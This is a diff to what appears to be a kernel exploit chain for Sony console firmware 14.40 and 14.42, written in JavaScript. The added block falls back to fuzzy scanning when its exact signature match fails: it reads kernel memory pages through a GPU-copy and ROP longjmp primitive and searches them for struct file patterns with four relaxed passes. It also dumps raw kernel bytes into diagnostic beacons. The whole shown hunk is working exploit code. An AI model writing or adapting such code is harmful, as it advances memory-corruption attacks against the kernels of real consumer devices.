@@ -8745,8 +8745,117 @@ return;
     const p12fdPgSum = p12fdPayPages.length
       ? p12fdPayPages.map((i) => `p${i}=${p12fdAll[i].pays}/${p12fdAll[i].ptrs}/${p12fdAll[i].nz.toString(16)}/${p12fdAll[i].qoff8.toString(16)}`).join(',')
       : `none|pages=${p12fdAll.length}|firstAll=` + p12fdAll.slice(0, 128).map((s, i) => `${i}:${s.pays}/${s.ptrs}/${s.nz.toString(16)}/${s.qoff8.toString(16)}`).join(',');
-    const p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
+    let p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
       filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
+
+    // ── 14.42 fuzzy fallback ─────────────────────────────────────────────
+    // On 14.42 the exact PAY0/PAY1 signature may differ from earlier firmware
+    // (kernel struct layout or initialisation values changed).  Sony added
+    // BUDGET_FD_FILE tracking (visible in klog as "called fdescfree(), but
+    // remain BUDGET_FD_FILE") which may shift struct file fields by 4-8 bytes.
+    // When the precise scan finds nothing, re-scan promising pages using
+    // multiple relaxed-match strategies and dump diagnostics.
+    if (p12fdEntries.length === 0 && (GOT_FW === '14.42' || GOT_FW === '14.40')) {
+      const fuzzyPages = [];
+      // Collect pages that have kernel pointers but no exact payload matches.
+      for (let i = 0; i < p12fdAll.length && fuzzyPages.length < 16; i++) {
+        const s = p12fdAll[i];
+        if (s && s.ptrs > 0 && s.pays === 0) fuzzyPages.push(i);
+      }
+
+      if (fuzzyPages.length > 0) {
+        // Dump the first 128 bytes of up to 4 fuzzy pages for offline analysis.
+        const diagParts = [];
+        for (let d = 0; d < Math.min(fuzzyPages.length, 4); d++) {
+          const pi = fuzzyPages[d];
+          const va = p12fdPageVa(pi);
+          p12_setup_gpu_copy(va, 0x80); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          const bytes = [];
+          for (let b = 0; b < 0x80; b++) {
+            bytes.push(stage_view.getUint8(p12_dst_off + b).toString(16).padStart(2, '0'));
+          }
+          diagParts.push(`p${pi}=` + bytes.join(''));
+        }
+        beacon('P12FD_FUZZY_DIAG', `fw=${GOT_FW}|` + diagParts.join('|'));
+        flush_beacons();
+        try { logger.info('P12FD_FUZZY_DIAG|' + diagParts.join('|')); } catch (ignore) {}
+
+        // ── Multi-pass fuzzy scanner ───────────────────────────────────
+        // Tries several strategies to catch a shifted or altered struct file:
+        //   pass 0 – original fuzzy: PAY0 hi16=0x0200, PAY1 hi16=0x0400
+        //   pass 1 – struct shifted +8: PAY0 hi16=0x0200 at off+0x10, PAY1 hi16=0x0400 at off+0x18
+        //   pass 2 – broader PAY0: hi16 in 0x0200..0x02FF, PAY1 hi16 in 0x0400..0x04FF
+        //   pass 3 – kernel-pointer heuristic: q0=kptr, q8=small-int, q10=kptr
+        const p12fdFuzzyScan = (base, pass) => {
+          let pays = 0, sampleOff = -1, sampleQ0 = 0n;
+          const payOff8  = pass === 1 ? 0x10 : 8;
+          const payOff10 = pass === 1 ? 0x18 : 0x10;
+          for (let off = 0; off + Math.max(payOff10, payOff8) + 8 <= 0x1000; off += 8) {
+            const q0lo = stage_view.getUint32(base + off, true);
+            const q0hi = stage_view.getUint32(base + off + 4, true);
+            const q8lo = stage_view.getUint32(base + off + payOff8, true);
+            const q8hi = stage_view.getUint32(base + off + payOff8 + 4, true);
+            const q10lo = stage_view.getUint32(base + off + payOff10, true);
+            const q10hi = stage_view.getUint32(base + off + payOff10 + 4, true);
+
+            let ok = false;
+            if (pass <= 1) {
+              // Pass 0/1: PAY0 hi16=0x0200, lo32=0xffffffff; PAY1 hi16=0x0400
+              const pay0HiMatch = (q8hi & 0xFFFF0000) === 0x02000000;
+              const pay0LoMatch = q8lo === 0xffffffff;
+              const pay1HiMatch = (q10hi & 0xFFFF0000) === 0x04000000;
+              ok = pay0HiMatch && pay0LoMatch && pay1HiMatch;
+            } else if (pass === 2) {
+              // Pass 2: broader PAY0 hi16 0x0200-0x02FF, PAY1 hi16 0x0400-0x04FF
+              const pay0HiOk = (q8hi & 0xFF00FFFF) >= 0x02000000 && (q8hi & 0xFF00FFFF) <= 0x02FF0000 && (q8hi & 0xFFFF0000) === (q8hi & 0xFF00FFFF);
+              const pay0LoOk = q8lo === 0xffffffff;
+              const pay1HiOk = (q10hi & 0xFF00FFFF) >= 0x04000000 && (q10hi & 0xFF00FFFF) <= 0x04FF0000 && (q10hi & 0xFFFF0000) === (q10hi & 0xFF00FFFF);
+              ok = pay0HiOk && pay0LoOk && pay1HiOk;
+            } else if (pass === 3) {
+              // Pass 3: kernel-pointer heuristic – q0 is a kptr, q8 is a small
+              // int (<= 0x1000), q10 is a kptr.
+              const q0kptr = q0hi >= 0xffff8000 && !(q0hi === 0xffffffff && q0lo === 0xffffffff);
+              const q8small = q8hi === 0 && q8lo <= 0x1000;
+              const q10kptr = q10hi >= 0xffff8000 && !(q10hi === 0xffffffff && q10lo === 0xffffffff);
+              ok = q0kptr && q8small && q10kptr;
+            }
+            if (ok && q0hi >= 0xffff8000 && !(q0hi === 0xffffffff && q0lo === 0xffffffff)) {
+              pays++;
+              if (sampleOff < 0) {
+                sampleOff = off;
+                sampleQ0 = BigInt(q0lo) | (BigInt(q0hi) << 32n);
+              }
+            }
+          }
+          return { pays, sampleOff, sampleQ0 };
+        };
+
+        // Try each pass on the fuzzy pages; stop at the first pass that finds hits.
+        for (let pass = 0; pass < 4 && p12fdPayPages.length === 0; pass++) {
+          for (const pi of fuzzyPages) {
+            p12_setup_gpu_copy(p12fdPageVa(pi), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+            p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+            const fs = p12fdFuzzyScan(p12_dst_off, pass);
+            if (fs.pays > 0 && fs.sampleOff >= 0 && fs.sampleQ0 > 0n) {
+              p12fdAll[pi].pays = fs.pays;
+              p12fdAll[pi].sampleOff = fs.sampleOff;
+              p12fdAll[pi].sampleQ0 = fs.sampleQ0;
+              p12fdAll[pi].sample = 'fuzzy-p' + pass;
+              p12fdPayPages.push(pi);
+              beacon('P12FD_FUZZY_HIT', `pass=${pass}|p=${pi}|off=0x${fs.sampleOff.toString(16)}|q0=0x${fs.sampleQ0.toString(16)}|pays=${fs.pays}`);
+              try { logger.info(`P12FD_FUZZY_HIT pass=${pass} p=${pi} off=0x${fs.sampleOff.toString(16)} q0=0x${fs.sampleQ0.toString(16)} pays=${fs.pays}`); } catch (ignore) {}
+            }
+          }
+        }
+        flush_beacons();
+
+        // Rebuild the entries list with any fuzzy hits included.
+        p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
+          filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
+      }
+    }
+
     if (p12fdEntries.length === 0) {
       verdict(`P12FD_ENTRY_MISS|${p12fdPgSum}`, 'fail');
       return;
